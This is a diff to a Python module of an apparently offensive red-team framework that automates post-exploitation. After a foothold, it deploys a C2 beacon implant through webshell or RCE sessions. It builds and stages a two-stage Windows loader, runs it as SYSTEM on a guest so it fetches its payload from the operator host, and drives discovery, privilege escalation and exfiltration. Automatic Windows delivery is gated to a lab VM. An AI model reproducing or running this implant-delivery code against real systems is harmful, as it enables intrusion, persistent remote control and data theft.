@@ -5,9 +5,14 @@ runner) publishes a shell-confirmed outcome, this module deploys the
 Linux beacon (``blacksandbeacon``) through the existing atomic exploit
 shell primitive and then drives the connected implant with the playbook
 ladder of :mod:`modules.beacon_loop` (awareness -> discovery -> privesc
--> exfiltration). The handoff is OS-aware: Windows hosts are skipped
-(beacon delivery for Windows runs through the lazyaddon prompt) and the
-beacon loop inherits the platform from the beacon records and
+-> exfiltration). The handoff is OS-aware: Windows hosts deploy the
+two-stage stage-1/2 loader through the WinBox guest agent, running the
+delivery-prep steps of ``apt_chain apt_compressloader_beacon``
+(beacon build, CompressLoader clone/build/wrap, staging) when the
+artefacts are missing, and — gated on the payload knob
+``loop_windows_hyperloader`` — probe the WHvP isolated execution
+environment afterwards with the ``winbox_hyperloader_whvp`` atomic
+spec. The beacon loop inherits the platform from the beacon records and
 ``sessions/os.json``.
 
 Contract:
@@ -28,6 +33,7 @@ import os
 import subprocess
 import sys
 import threading
+import time
 from collections.abc import Callable
 from datetime import UTC, datetime
 from pathlib import Path
@@ -288,14 +294,6 @@ def maybe_beacon_handoff(
     host = str(target or "").strip()
     if not host or not handoff_enabled():
         return False
-    try:
-        from modules.lazy_osinfer import host_os_for_target
-
-        if host_os_for_target(host) == "windows":
-            log(f"[handoff] windows beacon delivery not automated for {host}; use the lazyaddon prompt")
-            return False
-    except Exception:
-        pass
     sessions_dir.mkdir(parents=True, exist_ok=True)
     marker = _marker_path(host, sessions_dir)
     resolved_task = _resolve_task_id(task_id)
@@ -405,6 +403,21 @@ def _php2shell_session_for(target: str, payload: dict | None = None):
     return session_for_target(target, payload=payload)
 
 
+def _webshell_session_for(target: str, payload: dict | None = None):
+    """Resolve a command webshell session for one host (import seam).
+
+    Args:
+        target: Victim address.
+        payload: Payload mapping override.
+
+    Returns:
+        A live :class:`modules.webshell_session.HttpCmdSession`, or None.
+    """
+    from modules.webshell_session import session_for_target
+
+    return session_for_target(target, payload=payload)
+
+
 def _handoff_worker(
     target: str,
     source: str,
@@ -461,21 +474,20 @@ def _handoff_worker(
             shell_spec = open_shell(target, lhost=str(payload.get("lhost", "127.0.0.1") or "127.0.0.1"))
             if shell_spec is None:
                 rce_session = _php2shell_session_for(target, payload=payload)
-                if rce_session is None:
-                    tlog(f"[handoff] no exec-capable shell or php2shell RCE for {target}; cannot deliver beacon")
-                    _mark_status(target, sessions_dir, "failed")
-                    return
-                tlog(f"[handoff] php2shell HTTP RCE session confirmed on {target}")
+                if rce_session is not None:
+                    tlog(f"[handoff] php2shell HTTP RCE session confirmed on {target}")
+                else:
+                    rce_session = _webshell_session_for(target, payload=payload)
+                    if rce_session is None:
+                        tlog(
+                            f"[handoff] no exec-capable shell, php2shell RCE or command webshell "
+                            f"for {target}; cannot deliver beacon"
+                        )
+                        _mark_status(target, sessions_dir, "failed")
+                        return
+                    tlog(f"[handoff] command webshell session confirmed on {target}")
             elif "windows" in [str(platform).lower() for platform in (shell_spec.platforms or [])]:
                 _deploy_windows_beacon_winbox(payload, tlog, sessions_dir, target)
-                return
-            elif "windows" in [str(platform).lower() for platform in (shell_spec.platforms or [])]:
-                tlog(
-                    f"[handoff] {target} is a Windows foothold ({shell_spec.id}); "
-                    "blacksandbeacon is ELF-only — deploy the stage-1/2 chain instead: "
-                    "apt_chain apt_compressloader_beacon"
-                )
-                _mark_status(target, sessions_dir, "manual")
                 return
         except Exception as exc:
             tlog(f"[handoff] shell open for {target} failed: {exc}")
@@ -507,6 +519,136 @@ def _handoff_worker(
         _mark_status(target, sessions_dir, "failed")
 
 
+WINDOWS_LOADER_KNOB: str = "loop_windows_hyperloader"
+"""Payload flag that probes the WHvP isolated execution environment after
+the Windows beacon deploys (auto_pwn -> HyperLoader integration)."""
+
+_CHAIN_PREP_STEPS: str = (
+    "bind_http_port,c2_ready,beacon_build,loader_clone,"
+    "loader_build,stage_wrap,stage_bin,stage_loader,serve"
+)
+_CHAIN_PREP_DEADLINE_S: float = 1800.0
+_CHAIN_PREP_POLL_S: float = 15.0
+_LOADER_NAME: str = "loader4.exe"
+_STAGE_NAME: str = "payload.bin"
+
+
+def _flag(payload: dict, key: str) -> bool:
+    """Coerce one payload knob into a boolean.
+
+    Args:
+        payload: Payload mapping.
+        key: Knob name.
+
+    Returns:
+        True for truthy spellings.
+    """
+    value = payload.get(key)
+    if isinstance(value, bool):
+        return value
+    return str(value or "").strip().lower() in ("true", "yes", "on", "1")
+
+
+def _run_chain_prep(host: str, sessions_dir: Path, tlog: Callable[[str], None]) -> bool:
+    """Run the delivery-prep steps of the compressloader chain, detached.
+
+    Spawns ``lazyown.py --headless --run-chain`` with a ``--step`` filter so
+    only the C2 build phase executes (beacon build, CompressLoader
+    clone/build/wrap and staging — never the exploit entry steps: the
+    foothold already exists), then polls for the staged artefacts.
+
+    Args:
+        host: Target address (``--target`` for the chain).
+        sessions_dir: Sessions directory (prep log).
+        tlog: Log callback.
+
+    Returns:
+        True when ``sessions/loader4.exe`` and ``sessions/payload.bin`` exist.
+    """
+    loader = Path("sessions") / _LOADER_NAME
+    stage = Path("sessions") / _STAGE_NAME
+    if loader.exists() and stage.exists():
+        return True
+    command = (
+        f"apt_chain apt_compressloader_beacon --target {host} "
+        f"--step {_CHAIN_PREP_STEPS} --no-checkpoint"
+    )
+    log_path = sessions_dir / f"chain_prep_{_sanitize_filename(host)}.log"
+    worker_args = [
+        sys.executable,
+        "-u",
+        "lazyown.py",
+        "--headless",
+        "--json-output",
+        "--run-chain",
+        command,
+    ]
+    try:
+        sessions_dir.mkdir(parents=True, exist_ok=True)
+        tlog(f"[handoff] loader artefacts missing; running chain prep: {command}")
+        env = {key: value for key, value in os.environ.items() if not key.lower().endswith("_proxy")}
+        env["NO_PROXY"] = "*"
+        env["no_proxy"] = "*"
+        with open(log_path, "ab", buffering=0) as log_file:
+            subprocess.Popen(
+                worker_args,
+                stdout=log_file,
+                stderr=subprocess.STDOUT,
+                cwd=str(Path(__file__).resolve().parent.parent),
+                env=env,
+                start_new_session=True,
+            )
+    except OSError as exc:
+        tlog(f"[handoff] chain prep spawn failed: {exc}")
+        return False
+    deadline = time.time() + _CHAIN_PREP_DEADLINE_S
+    while time.time() < deadline:
+        time.sleep(_CHAIN_PREP_POLL_S)
+        if loader.exists() and stage.exists():
+            tlog("[handoff] chain prep complete: loader4.exe + payload.bin staged")
+            return True
+    tlog(
+        f"[handoff] chain prep deadline reached without both artefacts "
+        f"(loader={loader.exists()} stage={stage.exists()}); inspect {log_path.name}"
+    )
+    return loader.exists() and stage.exists()
+
+
+def _run_hyperloader_probe(target: str, tlog: Callable[[str], None]) -> None:
+    """Probe the WHvP isolated execution environment on the lab guest.
+
+    Runs the ``winbox_hyperloader_whvp`` atomic spec (clone, mingw
+    cross-compile, VirtIO-FS staging, guest exec) so the handoff leaves
+    hypervisor-isolation evidence alongside the beacon. Never raises.
+
+    Args:
+        target: Target address.
+        tlog: Log callback.
+    """
+    try:
+        completed = subprocess.run(
+            [
+                sys.executable,
+                "-m",
+                "modules.atomic_exploit_bridge",
+                "run",
+                "--id",
+                "winbox_hyperloader_whvp",
+                "--rhost",
+                target,
+                "--feed",
+            ],
+            capture_output=True,
+            text=True,
+            timeout=600,
+            cwd=str(Path(__file__).resolve().parent.parent),
+        )
+        output = (completed.stdout or "") + (completed.stderr or "")
+        tlog(f"[handoff] hyperloader probe exit={completed.returncode}: {output.strip()[-400:]}")
+    except Exception as exc:
+        tlog(f"[handoff] hyperloader probe failed: {exc}")
+
+
 def _deploy_windows_beacon_winbox(
     payload: dict,
     tlog: Callable[[str], None],
@@ -517,8 +659,13 @@ def _deploy_windows_beacon_winbox(
 
     The guest agent runs as SYSTEM, so the detached loader (and the
     beacon it reflects in memory) inherits SYSTEM — the identity
-    evidence the gym challenges ask for. Requires the staged artefacts
-    from ``apt_chain apt_compressloader_beacon`` (sessions/loader4.exe).
+    evidence the gym challenges ask for. When the staged artefacts are
+    missing, the delivery-prep steps of
+    ``apt_chain apt_compressloader_beacon`` run first (chain prep, see
+    :func:`_run_chain_prep`), so a Windows shell from auto_pwn ends in a
+    deployed beacon without operator intervention. Non-lab Windows
+    targets are never touched: the chain's ``deliver=winrm`` path prints
+    the stage-1 one-liner for the operator's WinRM shell instead.
 
     Args:
         payload: Live payload.json mapping (lhost, http_port).
@@ -530,9 +677,15 @@ def _deploy_windows_beacon_winbox(
 
     from modules import winbox_gym
 
-    loader = _Path("sessions") / "loader4.exe"
-    if not loader.exists():
-        tlog("[handoff] sessions/loader4.exe not staged; run: apt_chain apt_compressloader_beacon")
+    status = winbox_gym.vm_status() or {}
+    vm_ip = str(status.get("ip", "") or "")
+    if vm_ip != target:
+        tlog(
+            f"[handoff] {target} is not the WinBox lab VM (agent IP {vm_ip or 'unknown'}); "
+            "blacksandbeacon is ELF-only — stage the delivery with "
+            "`apt_chain apt_compressloader_beacon deliver=winrm` and paste the one-liner "
+            "in the shell"
+        )
         _mark_status(target, sessions_dir, "manual")
         return
     lhost = str(payload.get("lhost", "") or "")
@@ -541,6 +694,10 @@ def _deploy_windows_beacon_winbox(
         tlog("[handoff] payload lhost empty; cannot stage beacon delivery")
         _mark_status(target, sessions_dir, "failed")
         return
+    if not _run_chain_prep(target, sessions_dir, tlog):
+        _mark_status(target, sessions_dir, "manual")
+        return
+    loader = _Path("sessions") / _LOADER_NAME
     tlog("[handoff] uploading loader over VirtIO-FS (guest agent runs as SYSTEM)")
     upload = winbox_gym.run_cli(["upload", str(loader)], timeout=180)
     if not upload.get("ok"):
@@ -561,13 +718,16 @@ def _deploy_windows_beacon_winbox(
         return
     tlog(f"[handoff] loader detached as SYSTEM; beacon pulls /s/payload.bin from {lhost}:{http_port}")
     verify = winbox_gym.run_cli(["exec", "--timeout", "60", "tasklist"], timeout=120)
-    running = "loader4.exe" in str(verify.get("output") or "").lower()
+    running = _LOADER_NAME in str(verify.get("output") or "").lower()
     if running:
         tlog("[handoff] loader4.exe confirmed running on the guest (SYSTEM)")
         _mark_status(target, sessions_dir, "deployed")
     else:
         tlog("[handoff] loader not visible yet — check-in may still land (stage wrap + fetch take a moment)")
         _mark_status(target, sessions_dir, "pending")
+    if _flag(payload, WINDOWS_LOADER_KNOB):
+        tlog("[handoff] probing the WHvP isolated execution environment (loop_windows_hyperloader)")
+        _run_hyperloader_probe(target, tlog)
 
 
 def _mark_status(target: str, sessions_dir: Path, status: str, client_id: str = "") -> None:
